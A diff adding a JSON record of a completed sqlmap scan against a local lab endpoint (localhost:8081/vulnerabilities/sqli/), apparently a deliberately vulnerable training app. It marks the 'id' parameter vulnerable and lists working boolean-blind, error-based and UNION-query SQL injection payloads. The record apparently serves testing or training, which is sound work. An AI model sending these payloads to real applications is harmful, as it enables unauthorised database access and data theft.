@@ -1,0 +1,20 @@
+{
+  "tool": "sqlmap_endpoint",
+  "url": "http://localhost:8081/vulnerabilities/sqli/",
+  "param": "id",
+  "method": "GET",
+  "http_status": 200,
+  "status": "completed",
+  "vulnerable": true,
+  "level": 1,
+  "risk": 1,
+  "verdict_line": "sqlmap identified the following injection point(s) with a total of 171 HTTP(s) requests:",
+  "payloads": [
+    "Type: boolean-based blind",
+    "Payload: id=1' OR NOT 6161=6161#&Submit=Submit",
+    "Type: error-based",
+    "Payload: id=1' AND EXTRACTVALUE(7501,CONCAT(0x5c,0x717a707a71,(SELECT (ELT(7501=7501,1))),0x716a7a7871))-- jTHD&Submit=Submit",
+    "Type: UNION query",
+    "Payload: id=1' UNION ALL SELECT CONCAT(0x717a707a71,0x70415242616d474f777a7379555a524e75456c64707a6b71484776764871494f7270567a54496b7a,0x716a7a7871),NULL#&Submit=Submit"
+  ]
+}
